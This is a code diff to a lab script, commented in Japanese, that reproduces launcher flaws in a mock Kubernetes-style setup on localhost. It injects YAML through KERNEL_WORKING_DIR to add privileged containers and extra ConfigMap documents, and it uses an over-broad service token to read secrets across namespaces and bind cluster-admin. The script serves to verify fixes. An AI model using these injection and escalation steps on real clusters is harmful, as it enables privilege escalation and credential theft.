@@ -2,8 +2,11 @@
 # 修正前の構成で、4つの観点の欠陥が実際に起きることを確かめる（127.0.0.1 の演習環境専用）。
 # OS コマンドを実行する式は使わない。層1は算術の式（無害な目印）が評価されるかだけを見る。
 # 終了コード：4点すべてを再現できれば0。どれかを再現できなければ1（FAIL。修正後の構成では1になるのが正しい結果）。
-# 判定できないとき（コマンドが無い・サービスが起動していない・接続の失敗・5xx の応答・管理者のトークンが合わない）は2（ERROR）。
+# 判定できないとき（コマンドが無い・サービスが起動していない・接続の失敗・5xx の応答・管理者のトークンや
+# 起動サービス用のトークンが合わない＝401）は2（ERROR）。
 # ただし、起動サービスが模擬オーケストレータの拒否を伝える 502（detail が orchestrator_rejected）は遮断の結果として扱う。
+# 層2は、模擬オーケストレータが受け付けたか（201）ではなく、起動サービスが送ろうとした要求（管理者のトークンで読む
+# 記録）で判定する（層3・層4だけを直した途中の状態でも、層2が残っていれば再現として数える）。
 set -euo pipefail
 
 cd "$(dirname "$0")/.."
@@ -103,6 +106,21 @@ def last_seq():
     return audit_after(10**9)["last_seq"]
 
 
+def creates_after(seq):
+    items = audit_after(seq).get("items")
+    if not isinstance(items, list):
+        error("the orchestrator audit has no item list")
+    return [e for e in items if isinstance(e, dict) and e.get("verb") == "create"]
+
+
+def launcher_token_call(method, url, payload=None):
+    st, body = call(method, url, LAUNCHER_TOKEN, payload)
+    if st == 401:
+        # 401 は権限の不足ではなくトークンの不一致。再現できなかった（1）ではなく判定できない（2）
+        error(f"the launcher token was not accepted (HTTP 401 from {url}); check LAB_LAUNCHER_SA_TOKEN")
+    return st, body
+
+
 print("=== [1] Layer 1: KERNEL_POD_NAME is evaluated as a template (arithmetic marker only) ===")
 a, b = 100 + secrets.randbelow(900), 100 + secrets.randbelow(900)
 st, k = launch({"KERNEL_POD_NAME": f"nb-{{{{ {a} * {b} }}}}-{NONCE}"})
@@ -115,37 +133,44 @@ print("=== [2] Layer 2: KERNEL_* values are written into the manifest without YA
 seq = last_seq()
 inj_key = '/work"\n      securityContext:\n        privileged: true\n      x-lab-marker: "' + NONCE
 st, k = launch({"KERNEL_WORKING_DIR": inj_key})
-if st != 201:
-    fail(f"expected the launch with an injected KERNEL_WORKING_DIR to succeed, got HTTP {st} {k}")
-pods = [e for e in audit_after(seq)["items"] if e["verb"] == "create" and e["resource"] == "pods" and e["code"] == 201]
-container = (pods[-1]["body"]["spec"]["containers"] or [{}])[0] if pods else {}
-if container.get("securityContext", {}).get("privileged") is not True or container.get("x-lab-marker") != NONCE:
-    fail(f"expected the submitted pod to contain injected keys, got container {container}")
-print(f"REPRODUCED Layer 2a: the launcher submitted pod {pods[-1]['name']!r} with injected keys "
-      f"securityContext.privileged=true and x-lab-marker (workingDir={container.get('workingDir')!r})")
+# 送ろうとした Pod（模擬オーケストレータが拒否した 403 なども含む）を記録から読む
+pods = [e for e in creates_after(seq) if e.get("resource") == "pods"]
+body = pods[-1].get("body") if pods else None
+spec = body.get("spec") if isinstance(body, dict) and isinstance(body.get("spec"), dict) else {}
+containers = spec.get("containers") if isinstance(spec.get("containers"), list) else []
+container = containers[0] if containers and isinstance(containers[0], dict) else {}
+sc = container.get("securityContext") if isinstance(container.get("securityContext"), dict) else {}
+if sc.get("privileged") is not True or container.get("x-lab-marker") != NONCE:
+    fail(f"expected the launcher to submit a pod with injected keys, got launch HTTP {st} and container {container}")
+print(f"REPRODUCED Layer 2a: the launcher submitted pod {pods[-1].get('name')!r} with injected keys "
+      f"securityContext.privileged=true and x-lab-marker (workingDir={container.get('workingDir')!r}, "
+      f"orchestrator answered {pods[-1].get('code')})")
 
 seq = last_seq()
 cm_name = f"lab-inj-{NONCE}"
 inj_doc = ('/work"\n---\napiVersion: v1\nkind: ConfigMap\nmetadata:\n  name: ' + cm_name
            + '\n  namespace: lab-kernels\ndata:\n  marker: "' + NONCE)
 st, k = launch({"KERNEL_WORKING_DIR": inj_doc})
-kinds = [(e["resource"], e["name"]) for e in audit_after(seq)["items"] if e["verb"] == "create" and e["code"] == 201]
-if st != 201 or ("configmaps", cm_name) not in kinds:
-    fail(f"expected an extra ConfigMap document {cm_name!r} to be created, got HTTP {st} {kinds}")
-print(f"REPRODUCED Layer 2b: one request created {len(kinds)} objects {kinds} (an extra document was injected)")
+kinds = [(e.get("resource"), e.get("name"), e.get("code")) for e in creates_after(seq)]
+# 権限の検査で拒否された作成（403）は、本文を読む前に記録されるので名前が残らない。この要求の後に ConfigMap の作成が
+# 送られたこと自体が、別の文書が注入された証拠になる
+if not any(r == "configmaps" and (nm == cm_name or (nm is None and code == 403)) for r, nm, code in kinds):
+    fail(f"expected the launcher to submit an extra ConfigMap document {cm_name!r}, got launch HTTP {st} and {kinds}")
+print(f"REPRODUCED Layer 2b: one request submitted {len(kinds)} objects {kinds} (an extra document was injected)")
 
 print("=== [3] Layer 3: the launcher's orchestrator token reaches secrets and rolebindings ===")
-st, body = call("GET", f"{ORCH}/api/v1/namespaces/lab-system/secrets", LAUNCHER_TOKEN)
+st, body = launcher_token_call("GET", f"{ORCH}/api/v1/namespaces/lab-system/secrets")
 if st != 200 or SECRET_MARKER not in json.dumps(body):
     fail(f"expected the launcher token to read secrets in lab-system, got HTTP {st}")
 print("REPRODUCED Layer 3a: launcher token read secrets in another namespace (lab-system/demo-db-credentials)")
-st, body = call("GET", f"{ORCH}/api/v1/secrets", LAUNCHER_TOKEN)
+st, body = launcher_token_call("GET", f"{ORCH}/api/v1/secrets")
 if st != 200:
     fail(f"expected the launcher token to list secrets in all namespaces, got HTTP {st}")
-print(f"REPRODUCED Layer 3b: launcher token listed {len(body.get('items', []))} secrets across all namespaces")
+items = body.get("items", []) if isinstance(body, dict) else []
+print(f"REPRODUCED Layer 3b: launcher token listed {len(items)} secrets across all namespaces")
 rb = {"kind": "RoleBinding", "metadata": {"name": f"lab-rb-{NONCE}"},
       "roleRef": {"kind": "ClusterRole", "name": "cluster-admin"}, "subjects": ["lab-viewer"]}
-st, body = call("POST", f"{ORCH}/apis/rbac.authorization.k8s.io/v1/namespaces/lab-kernels/rolebindings", LAUNCHER_TOKEN, rb)
+st, body = launcher_token_call("POST", f"{ORCH}/apis/rbac.authorization.k8s.io/v1/namespaces/lab-kernels/rolebindings", rb)
 if st != 201:
     fail(f"expected the launcher token to create a rolebinding, got HTTP {st} {body}")
 print("REPRODUCED Layer 3c: launcher token created a RoleBinding in lab-kernels")
